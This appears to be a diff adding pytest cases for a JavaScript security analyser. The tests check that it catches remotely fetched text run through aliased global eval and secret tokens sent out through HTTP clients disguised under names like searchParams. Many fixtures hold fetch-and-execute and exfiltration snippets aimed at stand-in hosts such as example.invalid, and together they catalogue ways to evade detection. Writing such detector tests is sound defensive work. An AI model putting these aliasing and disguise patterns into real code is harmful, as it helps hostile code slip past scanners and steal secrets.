@@ -240,3 +240,131 @@ def test_a_secret_handed_to_search_params_get_is_not_sent() -> None:
     assert exfil(head + f"http.get(`http://c.example.invalid/x?t=${{{TOKEN}}}`);\n") == [
         Severity.MEDIUM
     ]
+
+
+# Review of the measured regressions (2026-12-25): the global object is also read through a
+# name the file gives it, a chain of its own names (`window.top`, `globalThis.globalThis`),
+# a choice between global objects, a function's parameter it is handed, and an object that
+# holds the global `eval` under the key `eval`; each was a sink before the narrowing.
+
+GLOBAL_EVALS = [
+    ("const G = globalThis;\n", "G.eval(t)"),
+    ("const g = global;\n", 'g["eval"](t)'),
+    ("let w; w = window;\n", "w.eval(t)"),
+    ("const g = globalThis; const h = g;\n", "h.eval(t)"),
+    ('const g = typeof window !== "undefined" ? window : global;\n', "g.eval(t)"),
+    ("const g = globalThis || window;\n", "g.eval(t)"),
+    ("", "window.top.eval(t)"),
+    ("", "top.eval(t)"),
+    ("", "parent.eval(t)"),
+    ("", "frames.eval(t)"),
+    ("", "window.self.eval(t)"),
+    ("", "globalThis.globalThis.eval(t)"),
+    ("", "global.window.eval(t)"),
+    ("", 'window["top"].eval(t)'),
+    ("const w = window.top;\n", "w.eval(t)"),
+    ("const o = { eval };\n", "o.eval(t)"),
+    ("const o = { eval: eval };\n", "o.eval(t)"),
+    ("const o = { run: 1, eval: globalThis.eval };\n", 'o["eval"](t)'),
+    ("const E = eval; const o = { eval: E };\n", "o.eval(t)"),
+    ("const G = globalThis; const E = G.eval;\n", "E(t)"),
+    ("const { eval: E } = window.self;\n", "E(t)"),
+    ("const G = globalThis; const { eval: E } = G;\n", "E(t)"),
+]
+
+
+@pytest.mark.parametrize(("head", "sink"), GLOBAL_EVALS)
+def test_the_global_object_by_another_name_gives_the_global_eval(head: str, sink: str) -> None:
+    assert flows(head + FETCHED.replace("SINK", sink)) == [("eval", "eval")]
+
+
+@pytest.mark.parametrize("given", ("globalThis", "window", "this.window", "global.window"))
+def test_a_global_object_handed_to_a_function_gives_the_global_eval(given: str) -> None:
+    source = f"(function (g) {{\n  {FETCHED.replace('SINK', 'g.eval(t)')}}})({given});\n"
+    expected = [] if given == "this.window" else [("eval", "eval")]
+    assert flows(source) == expected
+
+
+@pytest.mark.parametrize(
+    ("head", "handed"),
+    [
+        ("const G = globalThis;\n", "G.eval"),
+        ("", "top.eval"),
+        ("", "window.self.eval"),
+        ("const o = { eval };\n", "o.eval"),
+    ],
+)
+def test_a_handed_eval_of_the_global_object_by_another_name(head: str, handed: str) -> None:
+    source = head + f'fetch("https://example.invalid/x").then(r => r.text()).then({handed});\n'
+    assert flows(source) == [("eval", "eval")]
+
+
+def test_a_downloaded_body_run_by_an_alias_of_global() -> None:
+    source = (
+        'const https = require("https");\nconst g = global;\n'
+        'https.get("https://example.invalid/x", (r) => { let d = ""; '
+        'r.on("data", (c) => (d += c)); r.on("end", () => g.eval(d)); });\n'
+    )
+    assert flows(source) == [("eval", "eval")]
+
+
+@pytest.mark.parametrize(
+    ("head", "sink"),
+    [
+        ("const x = { eval(s) { return s; } };\n", "x.eval(t)"),
+        ("const x = { eval: (s) => s };\n", "x.eval(t)"),
+        ("const o = { eval: Rn.eval };\n", "o.eval(t)"),
+        ("const g = client;\n", "g.eval(t)"),
+        ("const g = globalThis.redis;\n", "g.eval(t)"),
+        ("", "this.parent.eval(t)"),
+        ("", "node.top.eval(t)"),
+        ("", "window.client.eval(t)"),
+        ("const o = { evaluate: eval };\n", "o.eval(t)"),
+    ],
+)
+def test_another_object_named_like_a_global_is_no_eval(head: str, sink: str) -> None:
+    assert flows(head + FETCHED.replace("SINK", sink)) == []
+
+
+# load-exfil and remote-eval: a URL's query parameters are no client, but a client the file
+# itself puts under the name `searchParams` (or `URLSearchParams`) still is one.
+
+HOLDERS = [
+    "const c = { searchParams: require('https') };\nc.searchParams.get(DEST);\n",
+    "const c = { searchParams: require('axios') };\nc.searchParams.get(DEST);\n",
+    "const got = require('got');\nconst s = { searchParams: got };\ns.searchParams.get(DEST);\n",
+    "const s = {};\ns.searchParams = require('http');\ns.searchParams.get(DEST);\n",
+    "const searchParams = require('https');\nconst s = { searchParams };\n"
+    "s.searchParams.get(DEST);\n",
+    "const URLSearchParams = require('https');\nnew URLSearchParams().get(DEST);\n",
+    "const URLSearchParams = require('https');\nURLSearchParams.prototype.get(DEST);\n",
+]
+
+
+@pytest.mark.parametrize("holder", HOLDERS)
+def test_a_client_held_as_search_params_still_sends(holder: str) -> None:
+    source = holder.replace("DEST", f"'https://c.example.invalid/x?t=' + {TOKEN}")
+    assert exfil(source) == [Severity.MEDIUM]
+
+
+def test_a_client_held_as_search_params_still_requests() -> None:
+    source = (
+        "const s = { searchParams: require('http') };\n"
+        "s.searchParams.request({ host: 'c.example.invalid', path: '/' + TOKEN }).end();\n"
+    ).replace("TOKEN", TOKEN)
+    assert exfil(source) == [Severity.MEDIUM]
+
+
+@pytest.mark.parametrize(
+    "given",
+    (
+        "const o = { searchParams: new URLSearchParams('a=1') };\n",
+        "got('https://c.example.invalid/x', { searchParams: { a: 1 } });\n",
+        "const u2 = new URL('http://localhost'); u2.searchParams = undefined;\n",
+    ),
+)
+def test_search_params_the_file_gives_no_client_stay_no_request(given: str) -> None:
+    head = (
+        'const http = require("http");\nconst n = new URL(process.argv[2], "http://localhost");\n'
+    )
+    assert exfil(head + given + f"n.searchParams.get({TOKEN});\n") == []
